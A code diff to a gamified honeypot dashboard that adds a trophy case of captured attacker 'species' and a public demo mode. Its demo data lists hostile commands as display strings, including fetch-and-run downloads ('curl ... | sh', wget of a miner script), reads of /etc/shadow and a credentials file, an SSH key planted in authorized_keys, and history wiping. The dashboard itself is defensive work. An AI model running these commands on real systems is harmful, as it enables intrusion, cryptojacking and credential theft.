@@ -190,11 +190,18 @@ header .wrap{display:flex;flex-wrap:wrap;align-items:center;justify-content:spac
 .card code{display:block;font:12px "JetBrains Mono",monospace;color:#9fb3c8;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
 .card .pw{color:var(--yl)}
 .empty{font-size:14px;color:var(--dim);padding:8px 0}
+.troph{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,270px),1fr));gap:12px;margin-bottom:18px}
+.troph .card{flex:none}
+.card .won{font-size:12px;color:var(--r)}
+.slot{border:1px dashed #3a2f58;background:#0b0912;min-height:120px;display:grid;place-items:center;text-align:center;color:var(--dim);font-size:13px;padding:14px}
+.slot b{display:block;font-size:22px;color:#3a2f58}
 </style>
 <section class="wrap" id="bestBox" hidden style="padding-bottom:16px">
   <div class="box">
     <div class="sub"><h2>Bestiary <em id="bestCount"></em></h2><span class="small">Every attacker becomes a card. Catch them all.</span></div>
     <div class="spg" id="speciesGrid"></div>
+    <p class="kind">Trophy case · the best specimen of each species, kept for good</p>
+    <div class="troph" id="trophies"></div>
     <p class="kind">Latest cards</p>
     <div class="cards" id="cards"></div>
   </div>
@@ -451,7 +458,7 @@ const fx=stage=>{
 };
 const drawGame=()=>{
   if(!G)return;
-  for(const id of ['progress','achBox','unlockRow','chip'])$(id).hidden=false;
+  for(const id of ['progress','achBox','unlockRow','chip'])$(id).hidden=id==='unlockRow'&&PUBLIC;
   const pct=Math.min(100,(G.xp-G.levelStart)/Math.max(1,G.levelNext-G.levelStart)*100);
   $('chipLv').textContent=$('lvNum').textContent=G.level;
   $('chipRank').textContent=$('lvRank').textContent=G.rank;
@@ -505,6 +512,13 @@ let B=null,WALLS=null,BOSSES=[],wallTab='current',PUBLIC=false;
 const ago=t=>{const d=(Date.now()-Date.parse(t))/1e3;return d<90?'just now':d<5400?Math.round(d/60)+' min ago':d<129600?Math.round(d/3600)+' h ago':Math.round(d/86400)+' days ago'};
 const dur=s=>s>=3600?(s/3600).toFixed(1)+' h':Math.round(s/60)+' min';
 const initials=n=>n.split(' ').map(w=>w[0]).join('').slice(0,2);
+const cardHTML=(c,extra='')=>`<article class="card rar-${c.rarity}">
+    <div class="top"><b>${esc(c.name)}</b><span class="tag">${esc(c.rarity)}</span></div>
+    <div class="meta">${esc(c.species)} · ${esc(c.country||'Unknown')} · <span class="mono">${esc(c.ip)}</span></div>
+    <div class="stats"><div><strong>${c.tarpitSec?dur(c.tarpitSec):'–'}</strong>in tarpit</div><div><strong>${it(c.logins)}</strong>logins</div><div><strong>${it(c.cmds)}</strong>commands</div></div>
+    ${PUBLIC?'':(c.passwords||[]).slice(0,2).map(p=>`<code class="pw">${esc(p)}</code>`).join('')}
+    ${(c.sample||[]).slice(0,3).map(x=>`<code>$ ${esc(x)}</code>`).join('')}
+    ${extra||`<div class="meta">first seen ${ago(c.first)} · last ${ago(c.last)}</div>`}</article>`;
 const drawBestiary=()=>{
   if(!B)return;$('bestBox').hidden=false;
   const found=B.species.filter(x=>x.found).length;
@@ -512,13 +526,11 @@ const drawBestiary=()=>{
   $('speciesGrid').innerHTML=B.species.map(x=>x.found
     ?`<div class="sp rar-${x.rarity}" title="${esc(x.desc)}"><div class="hex">${esc(initials(x.name))}</div><div><b>${esc(x.name)}</b><small>${esc(x.rarity)} · ${it(x.count)} seen</small></div></div>`
     :`<div class="sp off rar-${x.rarity}"><div class="hex">?</div><div><b>???</b><small>${esc(x.rarity)} · not found yet</small></div></div>`).join('');
-  $('cards').innerHTML=B.cards.length?B.cards.map(c=>`<article class="card rar-${c.rarity}">
-    <div class="top"><b>${esc(c.name)}</b><span class="tag">${esc(c.rarity)}</span></div>
-    <div class="meta">${esc(c.species)} · ${esc(c.country||'Unknown')} · <span class="mono">${esc(c.ip)}</span></div>
-    <div class="stats"><div><strong>${c.tarpitSec?dur(c.tarpitSec):'–'}</strong>in tarpit</div><div><strong>${it(c.logins)}</strong>logins</div><div><strong>${it(c.cmds)}</strong>commands</div></div>
-    ${(c.passwords||[]).slice(0,2).map(p=>`<code class="pw">${esc(p)}</code>`).join('')}
-    ${(c.sample||[]).slice(0,3).map(x=>`<code>$ ${esc(x)}</code>`).join('')}
-    <div class="meta">first seen ${ago(c.first)} · last ${ago(c.last)}</div></article>`).join('')
+  const T=B.trophies||{};
+  $('trophies').innerHTML=B.species.map(x=>T[x.id]
+    ?cardHTML(T[x.id],`<div class="won">Trophy since ${ago(T[x.id].won)}</div>`)
+    :`<div class="slot rar-${x.rarity}"><div><b>?</b>${esc(x.rarity)} species<br>not caught yet</div></div>`).join('');
+  $('cards').innerHTML=B.cards.length?B.cards.map(c=>cardHTML(c)).join('')
     :'<p class="empty">No interesting attackers yet: give the traps a few hours.</p>';
 };
 const drawWall=()=>{
@@ -581,12 +593,13 @@ const demo=()=>{
   const now=Date.now(),wk=new Date(now+(3*24+7)*36e5).toISOString();
   G={xp:4900,level:0,levelStart:0,levelNext:0,rank:'',streak:12,today:{tarpit:612,shell:340,bans:225,countries:40,streak:50,bonus:150},weekEnds:wk,
     ranks:[{lv:1,name:'Script Kiddie Hunter'},{lv:4,name:'Packet Ghoul'},{lv:7,name:'Ghost Operator'},{lv:10,name:'ICE Architect'},{lv:15,name:'Black Ice'}],
-    achievements:[['first_blood','First blood','Your very first ban',1,1],['hourglass','Hourglass','A bot stuck in the tarpit for 6+ hours',1,1],['bait','Took the bait','Someone read bank_credentials.txt',1,1],['not_today','Not today','Prompt injection blocked by the AI shell',0,1],['explorer','Explorer','Attacks from 10 countries',10,10],['globetrotter','Globetrotter','Attacks from 30 countries',23,30],['night_shift','Night shift','100 attacks between 3 and 6 am',64,100],['week_streak','Always on','A 7-day streak',7,7],['chatterbox','Chatterbox','500 commands typed in the fake shell',318,500],['iron_curtain','Iron curtain','100 IPs banned',100,100],['wall_of_ice','Wall of ice','1,000 IPs banned',412,1000],['stolen_time','Stolen time','1,000 hours wasted by bots',318,1000]].map(([id,name,desc,p,t])=>({id,name,desc,progress:p,target:t,unlocked:p>=t})),
+    achievements:[['first_blood','First blood','Your very first ban',1,1],['hourglass','Hourglass','A bot stuck in the tarpit for 6+ hours',1,1],['bait','Took the bait','Someone read bank_credentials.txt',1,1],['not_today','Not today','Prompt injection blocked by the AI shell',0,1],['explorer','Explorer','Attacks from 10 countries',10,10],['globetrotter','Globetrotter','Attacks from 30 countries',23,30],['night_shift','Night shift','100 attacks between 3 and 6 am',64,100],['week_streak','Always on','A 7-day streak',7,7],['chatterbox','Chatterbox','500 commands typed in the fake shell',318,500],['iron_curtain','Iron curtain','100 IPs banned',100,100],['wall_of_ice','Wall of ice','1,000 IPs banned',412,1000],['stolen_time','Stolen time','1,000 hours wasted by bots',318,1000],['boss_fight','Boss fight','A human typed in the fake shell',1,1],['zoologist','Zoologist','8 species in the bestiary',10,8]].map(([id,name,desc,p,t])=>({id,name,desc,progress:p,target:t,unlocked:p>=t})),
     challenges:[{id:'trap',name:'Trap 500 bots',unit:'',target:500,progress:342,reward:400,done:false},{id:'waste',name:'Waste 48 hours of bot time',unit:'h',target:48,progress:31,reward:300,done:false},{id:'countries',name:'Attacks from 15 countries',unit:'',target:15,progress:15,reward:200,done:true}],
     unlocks:[{id:'neon',kind:'theme',name:'Cyan neon',lv:1,color:'#18f0ff'},{id:'blood',kind:'theme',name:'Synthetic blood',lv:2,color:'#ff2a5f'},{id:'acid',kind:'theme',name:'Acid',lv:4,color:'#f6ff3a'},{id:'holo',kind:'theme',name:'Holographic',lv:8,color:'#b46bff'},{id:'phosphor',kind:'theme',name:'Green phosphor',lv:10,color:'#39ff88'},{id:'wire',kind:'globe',name:'Wireframe',lv:1},{id:'hologlobe',kind:'globe',name:'Holographic',lv:6},{id:'click',kind:'sound',name:'Terminal click',lv:3},{id:'alarm',kind:'sound',name:'ICE alarm',lv:8},{id:'glitch',kind:'effect',name:'Glitch on bans',lv:5},{id:'crt',kind:'effect',name:'CRT curvature',lv:9}]};
   const gain=(src,n)=>{const before=G.level;G.xp+=n;G.today[src]=(G.today[src]||0)+n;G.level=lvOf(G.xp);G.levelStart=LS(G.level);G.levelNext=LS(G.level+1);
     G.rank=[...G.ranks].reverse().find(r=>G.level>=r.lv).name;if(before&&G.level>before)toast({kind:'level',title:'Level '+G.level,text:G.rank,xp:0})};
   gain('tarpit',0);drawGame();
+  const T0=(name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,days)=>({name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,first:new Date(now-864e5*(days+1)).toISOString(),last:new Date(now-864e5*days).toISOString(),won:new Date(now-864e5*days).toISOString()});
   B={species:[['human','Human Operator','legendary','A real person typing by hand',1],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
     cards:[['Grumpy Human Operator #217','Human Operator','legendary','Romania','185.12.x.x',0,1,23,['root / Winter2024!'],['ls -la /srv','cat .bash_history','ssh -i id_rsa backup@10.0.0.4']],
       ['Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['nproc','wget http://[link]/xmrig.sh','chmod +x xmrig.sh']],
@@ -594,10 +607,22 @@ const demo=()=>{
       ['Sneaky Credential Thief #730','Credential Thief','rare','Netherlands','80.133.x.x',0,2,5,['admin / admin'],['cat /etc/passwd','cat /srv/invoices/bank_credentials.txt']],
       ['Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','Brazil','141.229.x.x',0,1,4,['root / root'],['cd /tmp; tftp -g -r x.arm7','chmod 777 x.arm7']]]
       .map(([name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample])=>({name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,first:new Date(now-864e5*3).toISOString(),last:new Date(now-36e5*2).toISOString()}))};
+  B.trophies={
+    human:T0('Grumpy Human Operator #217','Human Operator','legendary','Romania','185.12.x.x',0,1,23,['root / Winter2024!'],['cat .bash_history','ssh -i id_rsa backup@10.0.0.4'],1),
+    eraser:T0('Sneaky Trace Eraser #640','Trace Eraser','rare','Germany','91.204.x.x',0,2,14,['admin / admin'],['unset HISTFILE','history -c'],6),
+    squatter:T0('Greedy Squatter #318','Squatter','rare','Russia','193.56.x.x',0,4,11,['root / toor'],['crontab -l','echo ssh-rsa AAAA... >> .ssh/authorized_keys'],9),
+    thief:T0('Sneaky Credential Thief #730','Credential Thief','rare','Netherlands','80.133.x.x',0,2,9,['admin / admin'],['cat /etc/shadow','cat /srv/invoices/bank_credentials.txt'],3),
+    miner:T0('Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['wget http://[link]/xmrig.sh','./xmrig -o stratum+tcp://[link]'],2),
+    botnet:T0('Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','Brazil','141.229.x.x',0,1,6,['root / root'],['cd /tmp; tftp -g -r x.arm7','chmod 777 x.arm7'],4),
+    sleeper:T0('Patient Tarpit Sleeper #088','Tarpit Sleeper','uncommon','USA','45.22.x.x',61200,0,0,[],[],8),
+    dropper:T0('Clumsy Dropper #902','Dropper','common','India','103.77.x.x',0,1,5,['ubuntu / ubuntu'],['curl -s http://[link]/a.sh | sh'],5),
+    recon:T0('Tired Recon Drone #377','Recon Drone','common','Vietnam','14.161.x.x',0,1,8,['test / test'],['nproc','cat /proc/cpuinfo','free -m'],7),
+    knocker:T0('Lost Door Knocker #013','Door Knocker','common','Indonesia','36.88.x.x',1800,0,0,[],[],10)};
   WALLS={current:{week:'2026-W50',totalPasswords:1284,totalCommands:377,passwords:[['123456',412],['admin',301],['root',288],['password',190],['12345678',96],['qwerty',71],['raspberry',40],['ubuntu',33]].map(([k,n])=>({k,n})),
     patient:{name:'Patient Tarpit Sleeper #088',country:'USA',ip:'45.22.x.x',sec:22440},creative:'echo "pls dont delete" > /root/README_IMPORTANT.txt && cat /root/README_IMPORTANT.txt',
     commands:[['uname -a',181],['nproc',97],['cat /proc/cpuinfo',63],['wget http://[link]/x.sh',41],['history -c',12]].map(([k,n])=>({k,n})),species:[['Door Knocker',210],['Recon Drone',44],['Crypto Miner',12]].map(([k,n])=>({k,n}))},last:null};
   BOSSES=[{name:'Grumpy Human Operator #217',country:'Romania',ip:'185.12.x.x',secs:1260,date:new Date(now-864e5).toISOString(),cmds:[{cmd:'ls -la',out:'total 32\ndrwx------ 5 root root 4096 .\n-rw-r--r-- 1 root root  220 notes.txt'},{cmd:'cat notes.txt',out:'remember: backup key in /root/.ssh'},{cmd:'ls /root/.ssh',out:'authorized_keys  id_rsa  known_hosts'},{cmd:'ssh -i /root/.ssh/id_rsa backup@10.0.0.4',out:'ssh: connect to host 10.0.0.4 port 22: Connection timed out'}]}];
+  if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('term').closest('.box').hidden=true;$('stat').textContent='Demo of the public page'}
   drawBestiary();drawWall();drawBosses();
 
   setTimeout(()=>toast({kind:'achievement',title:'Hourglass',text:'A bot stayed in the tarpit for 6 h 14 min',xp:150}),2500);
